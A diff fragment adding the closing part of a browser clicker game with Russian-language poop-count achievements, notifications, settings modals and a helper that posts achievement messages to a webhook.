+                else goal = i * 25000;
+                
+                achieved = poopCount >= goal;
+                
+                if (achieved) {
+                    achievements[i] = true;
+                    showAchievementNotification(i);
+                    saveGame();
+                }
+            }
+            
+            loadAchievements();
+        }
+        
+        function showAchievementNotification(id) {
+            let title;
+            
+            if (id === 1) title = "Первая какашка";
+            else if (id === 2) title = "10 какашек";
+            else if (id === 3) title = "50 какашек";
+            else if (id === 4) title = "100 какашек";
+            else if (id === 5) title = "500 какашек";
+            else if (id === 6) title = "1,000 какашек!";
+            else if (id === 7) title = "5,000 какашек";
+            else if (id === 8) title = "10K клуб";
+            else if (id === 9) title = "50K клуб";
+            else if (id === 10) title = "100K клуб";
+            else if (id === 25) title = "500K клуб";
+            else if (id === 50) title = "Миллионер";
+            else if (id === 75) title = "10 миллионов";
+            else if (id === 100) title = "Легенда какашек";
+            else title = `${formatNumber(id * 25000)} какашек`;
+            
+            const notification = document.getElementById('notification');
+            notification.textContent = `Достижение получено: ${title}!`;
+            notification.classList.add('show');
+            
+            if (document.getElementById('soundEnabled').checked) {
+                const achievementSound = document.getElementById('achievementSound');
+                achievementSound.currentTime = 0;
+                achievementSound.play().catch(e => console.log("Audio play failed:", e));
+            }
+            
+            sendToWebhook(ACHIEVEMENT_WEBHOOK, {
+                content: `Пользователь ${currentUser} получил достижение: ${title}`
+            });
+            
+            setTimeout(() => {
+                notification.classList.remove('show');
+            }, 3000);
+        }
+        
+        function openAchievements() {
+            document.getElementById('achievementsModal').style.display = 'flex';
+        }
+        
+        function closeAchievements() {
+            document.getElementById('achievementsModal').style.display = 'none';
+        }
+        
+        // Настройки
+        function openSettings() {
+            document.getElementById('settingsModal').style.display = 'flex';
+        }
+        
+        function closeSettings() {
+            document.getElementById('settingsModal').style.display = 'none';
+        }
+        
+        // Вспомогательные функции
+        function sendToWebhook(url, data) {
+            fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(data),
+            })
+            .then(response => {
+                if (!response.ok) {
+                    console.error('Ошибка отправки на вебхук:', response.statusText);
+                }
+            })
+            .catch(error => {
+                console.error('Ошибка отправки на вебхук:', error);
+            });
+        }
+        
+        function showNotification(message, type = 'success') {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            
+            if (type === 'error') {
+                notification.style.background = 'linear-gradient(135deg, #f44336 0%, #d32f2f 100%)';
+                notification.style.borderLeft = '5px solid #b71c1c';
+            } else {
+                notification.style.background = 'linear-gradient(135deg, #4CAF50 0%, #388E3C 100%)';
+                notification.style.borderLeft = '5px solid #2E7D32';
+            }
+            
+            notification.classList.add('show');
+            
+            setTimeout(() => {
+                notification.classList.remove('show');
+            }, 3000);
+        }
+        
+        // Инициализация при загрузке страницы
+        window.onload = function() {
+            showLoginForm();
+        };
+    </script>
+</body>
+</html>
